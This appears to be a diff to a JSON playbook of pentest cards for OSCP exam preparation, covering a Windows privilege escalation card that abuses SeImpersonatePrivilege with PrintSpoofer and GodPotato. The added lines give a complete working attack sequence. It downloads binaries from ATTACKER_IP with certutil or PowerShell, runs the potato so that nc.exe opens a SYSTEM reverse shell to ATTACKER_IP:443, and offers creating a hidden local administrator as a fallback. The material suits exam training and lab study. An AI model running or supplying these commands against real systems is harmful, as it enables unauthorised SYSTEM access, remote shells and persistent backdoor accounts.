@@ -15549,19 +15549,23 @@
   "id": "v3-sa-39",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Token & privilege abuse (Potatoes)",
-  "description": "SeImpersonatePrivilege → potato attacks (PrintSpoofer, GodPotato, SweetPotato) for SYSTEM. This is the most common Windows privesc on OSCP.",
+  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM.",
   "commands": [
    {
     "cmd": "whoami /priv",
-    "explanation": "List your privileges - SeImpersonatePrivilege (or SeAssignPrimaryToken) is what the potatoes need"
+    "explanation": "On the box. SeImpersonatePrivilege (or SeAssignPrimaryTokenPrivilege) in the list - Enabled or Disabled, both count - is the green light. Absent means the potatoes do not apply at all"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
-    "explanation": "Transfer PrintSpoofer to the target"
+    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
+    "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -i -c \"C:\\Windows\\Temp\\rev.exe\"",
-    "explanation": "PrintSpoofer: impersonate SYSTEM and launch your reverse shell"
+    "cmd": "nc -lvnp 443",
+    "explanation": "On KALI, second terminal. The SYSTEM shell lands here"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "On the box: the potato and nc.exe. nc.exe is the payload - no msfvenom, no rev.exe to build. If certutil is blocked: powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\""
    }
   ],
   "links": [
@@ -15622,42 +15626,55 @@
     "text": "A reverse-shell payload staged (C:\\Windows\\Temp\\rev.exe) and a listener up, plus a way to transfer the potato binary"
    }
   ],
-  "expected": "whoami /priv prints a table of privileges with a State column. SeImpersonatePrivilege present and Enabled is the green light; service accounts (IIS, MSSQL) usually have it. A working potato prints an impersonation/SYSTEM message and your listener catches a shell running as NT AUTHORITY\\SYSTEM.",
-  "interpretation": "Being listed is not the same as being usable: read the State column, because a privilege that is present but Disabled can often still be enabled from the same process, but if SeImpersonatePrivilege is absent entirely the potatoes do not apply at all. Which potato works depends on the Windows build, so treat failure of one as a cue to try the next, not as proof the vector is dead: PrintSpoofer covers Windows 10 and Server 2016/2019, GodPotato reaches newer builds through Server 2022. A potato that returns no shell usually means the wrong variant for the OS, a payload caught by AV, or no listener - check those before abandoning the vector. SeImpersonate is the single most common Windows privesc on the exam, so exhaust the variants before moving on.",
+  "expected": "whoami /priv lists SeImpersonatePrivilege. certutil prints **** Online **** then CertUtil: -URLCache command completed successfully. The potato prints [+] lines (found privilege, impersonated SYSTEM, CreateProcessAsUser OK) and the nc listener on Kali says connect to ... from ... then a prompt - whoami there is nt authority\\system.",
+  "interpretation": "Three things fail on this card and none of them is the technique. certutil CANNOT_CONNECT means the Kali HTTP server is not running or you are on the wrong port - start it in ~/evil and retry. 'The system cannot find the file' means the transfer before it failed, so never chain to the run step until certutil said completed successfully. A potato that prints its [+] lines but no shell arrives is the callback: egress (try port 80), or AV quarantined nc.exe - the whoami-to-file alternative separates the two. PrintSpoofer needs the Print Spooler service, which is on by default on Win10 and Server 2016/2019; GodPotato does not and covers Server 2022 and Win11, so if the first says the spooler is unavailable go straight to the second. Do not use -i from a WinRM, web or nc shell - it needs a console. Being listed is not the same as being usable: a Disabled SeImpersonate still works, the exploit enables it; only an absent one rules the vector out.",
   "decision": [
    {
     "set": "done_find",
-    "when": "A potato returned a SYSTEM shell - you are done escalating on this host. Record it in Evidence, then: Scheduled tasks & startup programs."
+    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in Evidence, then: proof.txt and Windows post-exploitation."
    },
    {
     "set": "review",
-    "when": "SeImpersonate is present but every variant tried failed - try the remaining variants and confirm payload/listener before giving up."
+    "when": "SeImpersonate is present but the shell did not land - check the HTTP server, the listener port, then the whoami-to-file proof, then switch potato. Come back after each change."
    },
    {
     "set": "done_none",
-    "when": "No impersonation-class privilege is present - this vector does not apply, pivot to services/credentials/kernel. COMPLETE.",
+    "when": "No impersonation-class privilege is present - this vector does not apply, pivot to services, credentials or the kernel. COMPLETE.",
     "next": "v3-sa-40"
    },
    {
     "set": "blocked",
-    "when": "Potato binaries are killed by AV or transfer fails - find an AV-evasive build or another vector. Note what is missing, and come back when you have it."
+    "when": "Both potatoes are quarantined by AV the moment they land - note it and work another vector; return if you find a way to disable AV."
    }
   ],
   "alternatives": [
    {
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "PrintSpoofer, Win10 / Server 2016-2019: runs nc.exe as SYSTEM, your listener gets the shell. Use -c with a callback, not -i: -i only works from a real console and hangs over WinRM or a web shell"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe && C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
+    "explanation": "PrintSpoofer interactive: only from an RDP or local console session. Gives you the SYSTEM cmd in the same window, no listener needed"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c whoami > C:\\Windows\\Temp\\sys.txt\" && type C:\\Windows\\Temp\\sys.txt",
+    "explanation": "Proof that the potato works before the shell: nt authority\\system in the file means the only remaining problem is the callback (egress, AV eating nc.exe)"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "explanation": "No callback possible at all: add a local admin as SYSTEM and come back in over RDP / WinRM / psexec with it"
+   },
+   {
     "cmd": "whoami /groups",
-    "explanation": "whoami /groups - check for Backup Operators, DnsAdmins and similar privileged groups too"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\GodPotato.exe -cmd \"C:\\Windows\\Temp\\rev.exe\"",
-    "explanation": "GodPotato - the variant for newer Windows builds when PrintSpoofer fails"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\SweetPotato.exe -e EfsRpc -p C:\\Windows\\Temp\\rev.exe",
-    "explanation": "SweetPotato with the EfsRpc technique - another variant to try"
+    "explanation": "No SeImpersonate: check the groups instead - Backup Operators, DnsAdmins, Server Operators have their own card"
    }
   ],
-  "install": "PrintSpoofer, GodPotato and SweetPotato are not on this Kali - download the release binaries from GitHub before the exam and serve them with python3 -m http.server. Pick by OS: PrintSpoofer for Server 2016-2019 / Win10, GodPotato for anything newer."
+  "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
+  "workflow": true
  },
  {
   "id": "v3-sa-40",
